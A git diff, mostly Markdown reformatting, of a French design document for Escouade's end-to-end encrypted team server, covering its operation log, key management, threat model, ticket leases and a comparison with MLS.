@@ -5,11 +5,13 @@ Conception du 2026-11-14 (ESC-450), pour la 2.3. Ce document décrit le **logici
 Les coûts sont donnés en jours d'agent (j), comme dans `docs/EDITOR-STUDY.md` : le temps d'un agent qui fait le ticket, tests compris. Ce sont des ordres de grandeur, pas des engagements.
 
 Les documents liés :
+
 - `docs/TODO-2.3.md`, chapitre « Un serveur pour l'équipe » : la demande ;
 - `docs/REMOTE.md` : la fondation du mode serveur, les espaces, l'app mobile ;
 - `docs/FACTORY.md` : l'onglet Docs et la mémoire partagée ;
 - `docs/STORE.md` : le store public, ses contrôles, sa signature et sa liste de révocation ;
-- la spec d'Escouade : *Tickets partagés*, *.escouade.yml*, *Mémoire partagée*, *Réseau : proxy et certificats*, *Projets privés*.
+- [`docs/TEAM-MULTI.md`](TEAM-MULTI.md) : **plusieurs équipes par serveur** (ESC-857) : comptes, code d'équipe, demande validée par un administrateur, « Ajouter un serveur » sans console, le protocole d'équipe 2 ;
+- la spec d'Escouade : _Tickets partagés_, _.escouade.yml_, _Mémoire partagée_, _Réseau : proxy et certificats_, _Projets privés_.
 
 ## En bref
 
@@ -30,10 +32,11 @@ Ce qui existe, et ce que le serveur reprend.
   - `taken_by` dit qui l'a pris ;
   - une relecture par l'empreinte de chaque fichier (`reconcile`) ;
   - les conflits de git montrés, avec « Garder le mien » et « Prendre le sien ».
-  
+
   Escouade ne commite ni ne pousse jamais ces fichiers : le transport, c'est le git de chacun. Deux limites viennent de là :
   - **rien n'est en direct** : un changement attend un push puis un pull ;
   - **deux personnes peuvent prendre le même ticket** : la spec le prévoit comme un cas limite (« la carte le dit, l'agent continue »), car git ne sait pas faire une prise atomique.
+
 - **`.escouade.yml`** (ESC-146, `src-tauri/src/projectfile.rs`) :
   - `KEYS` est la seule liste des clés ; le lecteur, l'écriture et le schéma en viennent ;
   - un réglage changé sur le poste passe devant le fichier (`ProjectShared::local`) ;
@@ -43,6 +46,7 @@ Ce qui existe, et ce que le serveur reprend.
   - `plugins.recommended` propose des plugins, n'installe rien.
 
   Ces règles sont déjà la moitié de la réponse au piège du hook (§6.5).
+
 - **L'onglet Docs et la mémoire** (`docs/FACTORY.md`) : la spec, les décisions, les documents et la mémoire vivent sous `.escouade/`, dans le dépôt. Escouade ne les commite jamais seul. Une branche fixe des docs a son mécanisme de copie par ticket, versée à la validation (`docsticket.rs`) : le serveur le reprendra (§2.7).
 - **Le store public** (`docs/STORE.md`) :
   - onze contrôles automatiques ;
@@ -77,39 +81,43 @@ Ce qui existe, et ce que le serveur reprend.
   - les fichiers lourds (documents, images, conversations passées) sur le disque ou dans un stockage compatible S3.
 
   Il ne lance aucun agent, aucune commande, aucun plugin. Il n'a ni WebView, ni harness, ni clé de contenu.
+
 - **Le client** : une crate nouvelle, `escouade-team`, dans le cœur. Elle porte :
   - les clés et le journal des membres ;
   - la synchronisation et la copie locale ;
   - la couche des réglages imposés.
 
   L'interface la voit par les commandes du cœur, comme le reste.
+
 - **Les stratégies du poste** (§6.3) : une crate à part, `escouade-policy`, qui lit le registre, les préférences gérées de macOS ou `/etc`. Elle ne dépend pas du serveur.
 
 ### 2.2 Ce qui part au serveur, ce qui reste sur le poste
 
-| Quoi | Sur le serveur (chiffré) | Reste sur le poste |
-| --- | --- | --- |
-| Tickets d'équipe | titre, description, critères, colonne, « Après », personnes, images et fichiers joints | boucles, coût, avancement, critères cochés, compte, modèle, agent, branche (comme ESC-190) |
-| Prise d'un ticket | qui le tient (un id d'appareil), jusqu'à quand : **en clair**, pour que le serveur garantisse la prise (§4.2) | |
-| Spec, décisions, documents | pages, décisions, fichiers déposés | texte extrait, index, vecteurs (recalculés) |
-| Mémoire partagée | souvenirs et leur provenance (§8) | index et vecteurs |
-| Liste des projets | nom, dépôts (adresses), branche par défaut, `.escouade.yml` d'équipe | le dossier, le worktree, les réglages du poste |
-| Réglages imposés | le `.escouade.yml` d'équipe signé, son historique | les approbations des commandes, les stratégies du poste |
-| Store privé | archives des plugins, signatures, liste de révocation | plugins installés |
-| Coûts | totaux par jour (§10) | le détail par tour |
-| Agent passé à un collègue | la conversation et le travail non commité, le temps du passage (§11) | |
-| Comptes des harness, secrets, jetons | **jamais** | trousseau |
-| Conversations des agents | **jamais**, hors passage | journal local |
-| Code | **jamais** : il reste chez l'hébergeur de code | dépôt |
+| Quoi                                 | Sur le serveur (chiffré)                                                                                      | Reste sur le poste                                                                         |
+| ------------------------------------ | ------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------ |
+| Tickets d'équipe                     | titre, description, critères, colonne, « Après », personnes, images et fichiers joints                        | boucles, coût, avancement, critères cochés, compte, modèle, agent, branche (comme ESC-190) |
+| Prise d'un ticket                    | qui le tient (un id d'appareil), jusqu'à quand : **en clair**, pour que le serveur garantisse la prise (§4.2) |                                                                                            |
+| Spec, décisions, documents           | pages, décisions, fichiers déposés                                                                            | texte extrait, index, vecteurs (recalculés)                                                |
+| Mémoire partagée                     | souvenirs et leur provenance (§8)                                                                             | index et vecteurs                                                                          |
+| Liste des projets                    | nom, dépôts (adresses), branche par défaut, `.escouade.yml` d'équipe                                          | le dossier, le worktree, les réglages du poste                                             |
+| Réglages imposés                     | le `.escouade.yml` d'équipe signé, son historique                                                             | les approbations des commandes, les stratégies du poste                                    |
+| Store privé                          | archives des plugins, signatures, liste de révocation                                                         | plugins installés                                                                          |
+| Coûts                                | totaux par jour (§10)                                                                                         | le détail par tour                                                                         |
+| Agent passé à un collègue            | la conversation et le travail non commité, le temps du passage (§11)                                          |                                                                                            |
+| Comptes des harness, secrets, jetons | **jamais**                                                                                                    | trousseau                                                                                  |
+| Conversations des agents             | **jamais**, hors passage                                                                                      | journal local                                                                              |
+| Code                                 | **jamais** : il reste chez l'hébergeur de code                                                                | dépôt                                                                                      |
 
 ### 2.3 Le serveur, exposé
 
 Le mode serveur de `docs/REMOTE.md` ne s'expose jamais sur Internet : il lance des agents et des terminaux. Le serveur d'équipe est différent :
+
 - il ne garde que des données chiffrées ;
 - il n'exécute rien ;
 - tous les membres doivent l'atteindre, souvent sans VPN commun.
 
 Il peut donc écouter en HTTPS. Les défenses :
+
 - aucune route sans authentification, sauf l'entrée par une invitation ;
 - une limite de débit par adresse (une adresse IPv6 par son /64) et par appareil ;
 - **des bornes partout** (SR2-05 à SR2-07, ESC-639) : les défis en attente comptés par appareil (deux, le plus récent l'emporte) et par équipe (1 024), les sessions par appareil (huit), si bien qu'une équipe n'empêche jamais les autres de se connecter ; un délai pour l'en-tête (15 s), pour le corps (30 s plus sa longueur à 64 Kio/s) et pour une connexion muette (60 s) ; un plafond des connexions ouvertes, global (8 192) et par adresse (512) ; le relais d'appairage avec un créneau parmi 33 millions, un débit à lui par adresse et la réponse prise par le seul jeton de l'essai (128 bits) ;
@@ -120,6 +128,7 @@ Il peut donc écouter en HTTPS. Les défenses :
 - et, en option, derrière le VPN de l'entreprise.
 
 **Choix C1 : un binaire à part ou dans `escouade-server`.**
+
 - **A. Un binaire à part**, `escouade-team-server`, qui partage avec `escouade-server` les crates du transport et de l'authentification. Coût : un binaire de plus à publier et à signer (1 j de CI). Les deux rôles restent nets : l'un est aveugle et exposé, l'autre lance des agents et ne s'expose pas.
 - **B. Une sous-commande d'`escouade-server`.** Coût : rien à publier en plus, mais un même programme mêle un service exposé et un service qui exécute du code. Une faille du premier atteint le second.
 
@@ -130,6 +139,7 @@ Il peut donc écouter en HTTPS. Les défenses :
 Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X », « changer le titre de X », « déplacer X en revue », « écrire la page P, version 4 ». Chaque opération est chiffrée et signée sur le poste qui l'écrit. Le serveur lui donne un numéro d'ordre par projet, la garde et la diffuse. Chaque poste rejoue le journal dans sa copie locale (SQLite, dans le dossier de données d'Escouade, par équipe et par projet). L'interface lit la copie locale, jamais le serveur.
 
 **Choix C2 : le modèle de fusion.**
+
 - **A. Un journal d'opérations, champ par champ, le dernier qui écrit gagne**, sous une horloge hybride (HLC). Les pages de spec vont en versions entières, avec une fusion à trois voies faite sur le poste ; un vrai conflit va à l'agent rédacteur, comme dans `docs/FACTORY.md`. Coût : environ 8 j. Les tickets, les décisions et les souvenirs sont faits de petits champs : le conflit y est rare et facile à montrer.
 - **B. Des CRDT partout** (Automerge ou Loro, chiffrés), une page de spec éditée à plusieurs en même temps comme dans un éditeur collaboratif. Coût : environ 14 j, plus un format qui grossit avec l'historique et qu'il faut compacter (le compactage chiffré est délicat). L'édition en direct à plusieurs d'une même page n'a pas été demandée.
 - **C. L'état tenu par le serveur**, le client en simple vue. Coût : le plus simple (environ 5 j), mais il demande que le serveur lise le contenu. C'est incompatible avec le bout en bout, et rien ne marche hors ligne.
@@ -137,6 +147,7 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
 **Recommandation : A.** B reste possible plus tard pour les pages de spec seules, sans changer le reste.
 
 **Ce que garde le journal.**
+
 - Chaque opération porte l'id de son auteur (membre et appareil) et sa signature, plus la tête du journal des membres qu'il connaissait (§3.7).
 - Le serveur ne peut pas réordonner les opérations d'un même appareil sans que ça se voie : chaque opération cite la précédente du même appareil.
 - Pour compacter, un instantané chiffré de l'état remplace le début du journal. Il est fait par un appareil de l'équipe et signé, au-delà de 10 000 opérations par exemple.
@@ -170,12 +181,14 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
   Ce sont des rôles par équipe, avec des accès par projet : un projet peut être limité à une partie des membres.
 
   **Une équipe garde un administrateur sur le serveur** (SR2-13, ESC-642) : le dernier administrateur non révoqué ne devient pas membre et n'est pas révoqué, ni par lui-même ni par un autre (`409 last_admin`, avec sa raison) ; on en nomme un autre d'abord. Sans cela, l'équipe n'aurait plus personne pour inviter ou restreindre un projet jusqu'à un jeton de récupération de l'opérateur. **Les appareils révoqués** restent listés, pour l'histoire de l'équipe, mais ne comptent plus dans ses 500 appareils (SR2-12) : une équipe qui renouvelle ses postes en inscrit toujours.
+
 - **Qui fait respecter les droits** :
   - le chiffrement (§3) : sans la clé d'un projet, son contenu ne se lit pas ;
   - le serveur, en défense en profondeur : il ne sert les objets d'un projet qu'aux appareils qui y ont accès, et refuse une écriture d'un lecteur.
 - **Les fichiers chiffrés** (documents, images, conversations passées, dépôts d'une passation, archives du store privé) suivent la même règle (SR2-03, ESC-638). Chacun est rattaché à sa pose à un projet, ou à l'équipe par l'un de ses propres flux (`/v1/projects/{p}/files/{f}`). Il se lit selon les droits de ce projet, et seuls l'appareil qui l'a posé et les administrateurs l'effacent : l'effacement est définitif. Un fichier posé avant, ou par l'ancienne route `/v1/files/{f}` gardée une version, n'est rattaché à rien : son auteur et les administrateurs le lisent seuls, et leur lecture sous un projet l'y rattache. La migration n'ouvre donc rien de plus qu'avant. Le dépôt d'une passation (§11) est effacé par qui passe la main, quand l'offre est finie.
 
 **Choix C3 : l'entrée par l'annuaire de l'entreprise (OIDC : Entra ID, Google, Keycloak).**
+
 - **A. Sans annuaire** : on entre par invitation (§3.3), et on sort quand un administrateur retire le membre. Coût : rien de plus.
 - **B. L'annuaire en plus** : le serveur demande une connexion OIDC avant de servir quoi que ce soit, et un compte désactivé dans l'annuaire perd l'accès au serveur. Les clés, elles, ne viennent toujours que d'un appareil d'administrateur. Une règle peut l'automatiser : « tout compte de @acme.fr, validé par l'annuaire, reçoit les clés ». L'appareil de l'administrateur vérifie alors lui-même le jeton signé par l'annuaire : le serveur ne peut pas en fabriquer un. Coût : environ 5 j, puis SCIM pour la sortie automatique (environ 3 j).
 
@@ -194,6 +207,7 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
   - La spec ne décrit donc jamais un comportement pas encore fusionné.
 
 **Choix C4 : les docs d'un projet d'équipe, sur le serveur ou dans le dépôt.**
+
 - **A. Toujours sur le serveur.** Coût : rien de plus, mais un projet open source perd sa spec publique dans le dépôt (Escouade lui-même l'a sous `.escouade/spec`).
 - **B. Au choix, par projet** : le serveur par défaut, ou « les docs restent dans le dépôt », le serveur ne portant alors que le Kanban et la mémoire. Coût : environ 2 j, car les deux chemins existent déjà (le dépôt aujourd'hui, le serveur demain).
 - **C. Le serveur, plus un export** de la spec vers le dépôt, en Markdown, à la demande. Coût : environ 2 j, en plus de A.
@@ -201,6 +215,7 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
 **Recommandation : B.** C se fera si on le demande.
 
 **Choix C5 : une passerelle `.yml` pendant la migration.**
+
 - **A. Pas de passerelle** : les `.yml` sont figés au rattachement, et les retardataires le voient. Coût : nul.
 - **B. Escouade réécrit les `.yml` depuis le serveur**, le temps d'une version. Coût : environ 4 j, et deux sources de vérité, avec leurs conflits.
 
@@ -210,13 +225,13 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
 
 ### 3.1 Contre qui
 
-| Menace | Ce qu'elle obtient |
-| --- | --- |
+| Menace                                                   | Ce qu'elle obtient                                                                                                                                                                                                          |
+| -------------------------------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
 | Le serveur piraté, ou son administrateur système curieux | des données chiffrées et des métadonnées (§3.8). Il ne peut ni lire, ni écrire au nom d'un membre, ni glisser une clé dans l'équipe (§3.7). Il peut refuser le service, retarder, ou montrer un état ancien, ce qui se voit |
-| Un membre qui part | rien de ce qui est écrit après son départ (§3.6). Il garde ce qu'il avait déjà lu : c'est inévitable |
-| Un appareil volé | rien après sa révocation. Avant : ce que le trousseau protège (session verrouillée, chiffrement du disque) |
-| Une sauvegarde du serveur qui fuit | des données chiffrées |
-| Un poste de membre compromis | **tout ce que ce membre lit**, ce qui est hors champ : ses agents tournent sur ce poste et lisent déjà le code et les docs |
+| Un membre qui part                                       | rien de ce qui est écrit après son départ (§3.6). Il garde ce qu'il avait déjà lu : c'est inévitable                                                                                                                        |
+| Un appareil volé                                         | rien après sa révocation. Avant : ce que le trousseau protège (session verrouillée, chiffrement du disque)                                                                                                                  |
+| Une sauvegarde du serveur qui fuit                       | des données chiffrées                                                                                                                                                                                                       |
+| Un poste de membre compromis                             | **tout ce que ce membre lit**, ce qui est hors champ : ses agents tournent sur ce poste et lisent déjà le code et les docs                                                                                                  |
 
 ### 3.2 Les clés
 
@@ -229,6 +244,7 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
   - macOS : le trousseau, et la Secure Enclave quand l'appareil en a une ;
   - iOS : la Secure Enclave ; Android : le Keystore ;
   - Linux : Secret Service quand il existe, sinon un fichier lisible du seul propriétaire, ce que l'interface dit, comme aujourd'hui (`docs/REMOTE.md`).
+
 - **La clé d'équipe** : une clé symétrique de 256 bits, numérotée par époque. Elle chiffre ce qui vaut pour toute l'équipe : la liste des projets, l'annuaire des membres (noms, rôles), le `.escouade.yml` d'équipe et le store privé. Elle est enveloppée (HPKE, RFC 9180) pour chaque appareil de chaque membre.
 - **Une clé par projet**, numérotée par époque elle aussi. Elle est enveloppée directement pour chaque appareil qui a accès au projet, et non par la clé d'équipe : un projet limité à quelques membres reste illisible pour les autres.
 - **Le contenu** :
@@ -246,6 +262,7 @@ Chaque projet d'équipe est un **journal d'opérations** : « créer le ticket X
 5. L'invité vérifie que le journal que le serveur lui montre part bien de l'**empreinte de l'équipe** portée par le lien. Le serveur ne peut pas lui montrer une fausse équipe.
 
 **Choix C6 : ce que porte le lien.**
+
 - **A. Un secret d'authentification seulement** (le parcours ci-dessus) : les clés arrivent quand un appareil d'administrateur passe en ligne, en quelques secondes si son Escouade est ouvert. Coût : environ 3 j. Un lien qui fuit ne donne que l'entrée, à condition de s'en servir le premier. L'invité légitime voit alors « invitation déjà utilisée », et l'administrateur est prévenu.
 - **B. Les clés elles-mêmes**, enveloppées sous une clé dérivée de `s` : on entre même si aucun administrateur n'est en ligne. Coût : environ 2 j. Mais un lien qui fuit (un e-mail transféré, un historique de messagerie) donne **le contenu**, sans que rien ne se voie.
 
@@ -270,6 +287,7 @@ Le contenu de l'équipe n'appartient pas au membre. Un membre qui perd tous ses 
 Le vrai risque : **tous les administrateurs perdent leurs appareils**. Il n'y a alors plus personne pour envelopper les clés, et l'équipe est perdue.
 
 **Choix C7 : la récupération de l'équipe.**
+
 - **A. Une clé de secours de l'équipe**, obligatoire à la création : 24 mots, montrés une fois au propriétaire, qui en retape trois pour prouver qu'il les a notés. Elle compte comme un appareil administrateur hors ligne : les clés lui sont enveloppées à chaque époque. On l'imprime, ou on la garde dans le gestionnaire de mots de passe de l'entreprise. Coût : environ 2 j.
 - **B. A, plus une clé de séquestre de l'organisation**, en option : une paire de clés tenue par le RSSI, à qui tout est enveloppé. L'organisation peut alors toujours lire le contenu, ce que certaines entreprises exigent (conformité, enquête interne). C'est un réglage de l'équipe, **montré à tous les membres** : « Cette équipe a une clé de séquestre : l'organisation peut lire son contenu. » Coût : environ 2 j de plus.
 - **C. Aucune récupération** : l'équipe est perdue avec ses administrateurs. Coût : nul, mais c'est inacceptable pour une entreprise.
@@ -277,6 +295,7 @@ Le vrai risque : **tous les administrateurs perdent leurs appareils**. Il n'y a 
 **Recommandation : B**, la clé de secours obligatoire, le séquestre en option, toujours affiché. Recommander aussi au moins deux administrateurs : l'interface le dit tant qu'il n'y en a qu'un.
 
 **L'enveloppe de secours est ancrée sur l'équipe** (ESC-632, constat SR2-09 de la revue de la 2.3). Tout appareil inscrit écrit dans le flux d'équipe, et HPKE en mode Base ne dit pas qui a scellé : sans plus, un membre (ou le serveur) pourrait sceller à la clé de secours, publique au registre, l'enveloppe d'un groupe MLS à lui, et le propriétaire qui tape ses 24 mots entrerait dans ce groupe. L'empreinte seule ne suffit pas : elle est faite de l'id du groupe et de la genèse, qu'un membre connaît et peut recopier dans un groupe à lui, où il se fait administrateur. Donc :
+
 - **Une ancre tirée des 24 mots** (HKDF, son propre libellé) : une clé de signature que seuls les appareils administrateurs tiennent. L'appareil qui fait les mots la garde (jamais les mots) et la donne à chaque autre appareil administrateur, scellée (HPKE) à la forme X25519 de sa clé de feuille, dans le flux d'équipe. Un membre ne la reçoit jamais ; sa moitié publique est au registre.
 - **Chaque enveloppe porte l'empreinte de l'équipe et deux signatures**, sur l'id du groupe, l'époque, l'empreinte et le chiffré : celle de la feuille de l'appareil administrateur qui l'a faite, et celle de l'ancre. Le commit d'un membre ne fait pas d'enveloppe : un appareil administrateur écrit celle de l'époque à son passage suivant.
 - **Avant toute adhésion**, l'appareil qui récupère vérifie : la signature de l'ancre (refaite depuis les mots) ; les **six mots de l'empreinte**, que l'utilisateur tape depuis la feuille de secours (jamais lus du serveur) ; puis, sur la GroupInfo (même groupe, même époque), que son registre donne cette empreinte, tient cette clé de secours et son ancre, et que la feuille qui a signé y est celle d'un administrateur. Une enveloppe qui ne passe pas est écartée ; la dernière qui passe sert.
@@ -293,11 +312,13 @@ Le vrai risque : **tous les administrateurs perdent leurs appareils**. Il n'y a 
   - il enveloppe ces clés pour les appareils restants.
 
   Tout ce qui s'écrit ensuite prend la nouvelle époque.
+
 - **L'ancien contenu** reste sous les anciennes clés. Le membre parti l'a déjà eu, et le tout rechiffrer ne lui retire rien. Le serveur ne le lui sert plus.
 - **Une rotation à la demande** (« Changer les clés de l'équipe ») sert après un incident.
 - Coût : compris dans le socle du chiffrement (§16, TS-2). Une rotation coûte une enveloppe HPKE par appareil restant : quelques millisecondes pour 200 appareils.
 
 **Choix C8 : rechiffrer l'historique à la rotation.**
+
 - **A. Non** (ci-dessus). Coût : nul.
 - **B. Oui, en option** : un appareil de l'équipe relit et rechiffre tout le contenu sous la nouvelle époque. Coût : environ 3 j, et du temps sur une grosse équipe. Le seul gain : une ancienne clé volée plus tard ne lit plus les vieilles sauvegardes du serveur.
 
@@ -322,6 +343,7 @@ Le point faible de tout système de ce genre : un serveur qui **glisse sa propre
   - le membre lui-même, pour révoquer l'un de ses appareils.
 
   Chaque client vérifie toute la chaîne depuis la genèse, et refuse une entrée signée par qui n'en avait pas le droit.
+
 - **On n'enveloppe une clé que pour un appareil inscrit au journal vérifié.** Sans la clé d'un administrateur, le serveur ne peut rien y inscrire.
 - **La fourche.** Le serveur ne peut pas forger d'entrée, mais il peut montrer deux journaux différents à deux membres. Chaque opération signée (§2.4) porte la tête du journal que son auteur connaissait. Un client qui reçoit une opération citant une tête qu'il ne connaît pas, et qui n'est pas dans sa chaîne, le dit : « Le serveur montre deux versions de l'équipe : contacte un administrateur. »
 - **L'empreinte de l'équipe** : l'empreinte de la genèse, en six mots, à comparer de vive voix si on veut. Elle est aussi dans chaque invitation (§3.3).
@@ -343,14 +365,14 @@ C'est le principe des chaînes de signatures de Keybase pour ses équipes, et de
 
 ### 3.8 Ce que le serveur voit (les métadonnées)
 
-| Visible du serveur | Caché au serveur |
-| --- | --- |
+| Visible du serveur                                                                                                                          | Caché au serveur                                                                     |
+| ------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------ |
 | l'existence de l'équipe, le nombre de membres et d'appareils, leurs clés publiques, leurs rôles (le journal est lisible, puisqu'il le sert) | les noms des membres (l'annuaire est chiffré) ; l'identifiant OIDC seulement si C3-B |
-| les adresses IP, les heures de connexion | le nom des projets, leurs dépôts |
-| le nombre de projets (des ids opaques), qui a accès à quel id | les titres, descriptions, critères et colonnes des tickets |
-| le nombre et la taille des objets, l'heure de chaque écriture, l'appareil qui l'a écrite | la spec, les décisions, les documents et leurs noms |
-| la prise des tickets : quel appareil tient quel id opaque, jusqu'à quand | la mémoire |
-| le compteur des numéros de tickets d'un projet (§4.2) | le `.escouade.yml` d'équipe, le store privé, les coûts |
+| les adresses IP, les heures de connexion                                                                                                    | le nom des projets, leurs dépôts                                                     |
+| le nombre de projets (des ids opaques), qui a accès à quel id                                                                               | les titres, descriptions, critères et colonnes des tickets                           |
+| le nombre et la taille des objets, l'heure de chaque écriture, l'appareil qui l'a écrite                                                    | la spec, les décisions, les documents et leurs noms                                  |
+| la prise des tickets : quel appareil tient quel id opaque, jusqu'à quand                                                                    | la mémoire                                                                           |
+| le compteur des numéros de tickets d'un projet (§4.2)                                                                                       | le `.escouade.yml` d'équipe, le store privé, les coûts                               |
 
 - **Ce que ça révèle** : l'activité (qui travaille quand, sur combien de projets, à quel rythme), et la taille des documents.
 - **Le bourrage**, en option : arrondir les tailles à des paliers. Il cache la taille, mais consomme plus de bande passante. Il n'est pas proposé au départ.
@@ -360,17 +382,18 @@ C'est le principe des chaînes de signatures de Keybase pour ses équipes, et de
 
 MLS (Messaging Layer Security) est le standard de l'IETF pour les groupes chiffrés de bout en bout. `openmls` en est une implémentation libre, en Rust (MIT).
 
-| | Le schéma proposé | MLS |
-| --- | --- | --- |
-| Changer les clés de N appareils | N enveloppes HPKE : trivial jusqu'à quelques milliers | log N par l'arbre TreeKEM : fait pour des groupes très grands |
-| Confidentialité persistante, sécurité après compromission | par les époques, à chaque départ ou à la demande | à chaque commit : plus fine |
-| Lire l'historique (le Kanban, la spec, ce qui a été écrit avant l'arrivée) | naturel : les clés de projet sont persistantes | contraire au modèle : MLS oublie les secrets des époques passées. Il faut une couche à part, des clés persistantes partagées dans le groupe (ce que font Matrix ou Wire) : on refait alors le schéma proposé, au-dessus de MLS |
-| Hors ligne, plusieurs écrivains | journal ordonné par le serveur, fusion sur le poste | chaque commit doit être ordonné par un service de distribution : possible, notre serveur l'ordonne, mais deux commits concurrents se rejettent, et un appareil longtemps hors ligne doit rattraper toutes les époques |
-| Glisser une clé | empêché par le journal signé | empêché par les credentials, mais la confiance dans leur émetteur reste à bâtir (le service d'authentification de MLS est hors du standard) |
-| Maturité, audit | des primitives standard, un assemblage à faire auditer | un standard, et des implémentations auditées pour une part |
-| Coût | environ 4 j pour le journal, compris dans TS-2 | environ 10 j de plus : `openmls`, sa persistance, ses groupes par projet, la couche des clés persistantes |
+|                                                                            | Le schéma proposé                                      | MLS                                                                                                                                                                                                                            |
+| -------------------------------------------------------------------------- | ------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| Changer les clés de N appareils                                            | N enveloppes HPKE : trivial jusqu'à quelques milliers  | log N par l'arbre TreeKEM : fait pour des groupes très grands                                                                                                                                                                  |
+| Confidentialité persistante, sécurité après compromission                  | par les époques, à chaque départ ou à la demande       | à chaque commit : plus fine                                                                                                                                                                                                    |
+| Lire l'historique (le Kanban, la spec, ce qui a été écrit avant l'arrivée) | naturel : les clés de projet sont persistantes         | contraire au modèle : MLS oublie les secrets des époques passées. Il faut une couche à part, des clés persistantes partagées dans le groupe (ce que font Matrix ou Wire) : on refait alors le schéma proposé, au-dessus de MLS |
+| Hors ligne, plusieurs écrivains                                            | journal ordonné par le serveur, fusion sur le poste    | chaque commit doit être ordonné par un service de distribution : possible, notre serveur l'ordonne, mais deux commits concurrents se rejettent, et un appareil longtemps hors ligne doit rattraper toutes les époques          |
+| Glisser une clé                                                            | empêché par le journal signé                           | empêché par les credentials, mais la confiance dans leur émetteur reste à bâtir (le service d'authentification de MLS est hors du standard)                                                                                    |
+| Maturité, audit                                                            | des primitives standard, un assemblage à faire auditer | un standard, et des implémentations auditées pour une part                                                                                                                                                                     |
+| Coût                                                                       | environ 4 j pour le journal, compris dans TS-2         | environ 10 j de plus : `openmls`, sa persistance, ses groupes par projet, la couche des clés persistantes                                                                                                                      |
 
 **Choix C9 : MLS ou le schéma proposé.**
+
 - **A. Le schéma proposé**, fait pour pouvoir migrer : les entrées du journal suivent la logique des propositions et des commits de MLS. Coût : compris dans le socle.
 - **B. MLS dès le départ.** Coût : environ 10 j de plus, une API qui bouge encore, et la couche de l'historique de toute façon.
 
@@ -381,6 +404,7 @@ MLS (Messaging Layer Security) est le standard de l'IETF pour les groupes chiffr
 Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le réseau), et le lit.
 
 **Ce qu'elle apporte** :
+
 - une recherche et un index tenus par le serveur, pour tous ;
 - une console web d'administration qui lit les tickets ;
 - les contrôles du store privé sur le serveur, comme le store public ;
@@ -389,6 +413,7 @@ Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le 
 - une fusion faite par le serveur (C2-C).
 
 **Ce qu'elle perd** :
+
 - un serveur piraté, ou son administrateur système, lit tout : la spec du produit, les décisions, les documents déposés (cahiers des charges, contrats), la mémoire. Ce sont souvent les secrets du produit ;
 - une sauvegarde qui fuit, aussi ;
 - le serveur peut écrire au nom d'un membre, sauf si on garde les signatures des auteurs ;
@@ -397,6 +422,7 @@ Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le 
 **Ce qu'elle ne change pas** : la signature des réglages imposés par les administrateurs (§6.5) reste obligatoire. Elle protège contre le piège du hook, qui ne dépend pas du chiffrement.
 
 **Choix C10 : le bout en bout, seul mode ou au choix.**
+
 - **A. Le bout en bout seulement.** Ce qui demande de lire passe par un appareil de l'équipe (§13). Coût : le socle chiffré, environ 15 j de plus que sans (TS-2, TS-3, et les contrôles du store privé sur un poste).
 - **B. Au choix, à la création de l'équipe.** Coût : deux chemins à tenir pour toujours, environ 10 j de plus que A, plus deux fois les tests et l'audit.
 - **C. Sans bout en bout.** Coût : environ 15 j de moins que A, mais tout ce que la colonne « perd » ci-dessus.
@@ -425,6 +451,7 @@ Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le 
 
   - Une seule demande passe ; les autres reçoivent « pris par l'appareil D ». Le poste traduit D en nom par l'annuaire chiffré.
   - La version attendue empêche de prendre un ticket qui vient d'être fermé ou déplacé.
+
 - **Le bail.** Le poste qui tient le ticket le renouvelle toutes les 3 minutes tant que son agent tourne. Il le rend quand l'agent s'arrête ou que le ticket passe « À tester ».
 - **Le jeton de prise** (`token`) croît à chaque prise. Toute écriture du ticket par son preneur le porte, et le serveur refuse celle d'un jeton dépassé. Un poste qui revient d'une coupure, alors qu'un autre a repris le ticket, ne peut plus le déplacer : c'est le « fencing token » des verrous distribués.
 - **Un bail expiré** (le poste en veille, coupé) :
@@ -435,6 +462,7 @@ Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le 
 - **Par le MCP** : `start_ticket` et `move_ticket` vers « En cours » passent par la prise, et refusent avec le nom de qui le tient. C'est la règle d'ESC-190, rendue sûre.
 
 **Choix C11 : le pilote auto et les tickets de l'équipe.**
+
 - **A. Il ne prend que les tickets de l'équipe qu'on lui confie** (assignés à soi, ou dans une colonne « À prendre » qu'on coche par projet). Coût : environ 1 j.
 - **B. Il prend tout ticket libre**, puisque la prise atomique supprime le risque de doublon. Coût : nul. Mais il dépense le quota de chacun sur le travail de tous, et une personne qui ne fait que relire voit des tickets démarrer chez elle.
 
@@ -468,14 +496,14 @@ Le serveur garde le contenu en clair (chiffré sur son disque, et en TLS sur le 
 
 Cinq sources, de la plus faible à la plus forte :
 
-| Rang | Source | Où | Peut |
-| --- | --- | --- | --- |
-| 1 | Les valeurs par défaut d'Escouade | l'app | tout |
-| 2 | L'équipe, recommandé | `.escouade.yml` d'équipe, partie `defaults` | proposer une valeur, que le dépôt et le poste changent |
-| 3 | Le dépôt | `.escouade.yml` du dépôt | comme aujourd'hui |
-| 4 | Le poste | Réglages, « Réglage local » | comme aujourd'hui : il passe devant le fichier |
-| 5 | L'équipe, imposé | `.escouade.yml` d'équipe, partie `enforced`, signée | verrouiller une valeur, ou une borne, pour les projets de l'équipe |
-| 6 | Le poste géré | stratégies ADMX, profil MDM, `/etc` (§6.3) | verrouiller pour toute l'app, tous les espaces |
+| Rang | Source                            | Où                                                  | Peut                                                               |
+| ---- | --------------------------------- | --------------------------------------------------- | ------------------------------------------------------------------ |
+| 1    | Les valeurs par défaut d'Escouade | l'app                                               | tout                                                               |
+| 2    | L'équipe, recommandé              | `.escouade.yml` d'équipe, partie `defaults`         | proposer une valeur, que le dépôt et le poste changent             |
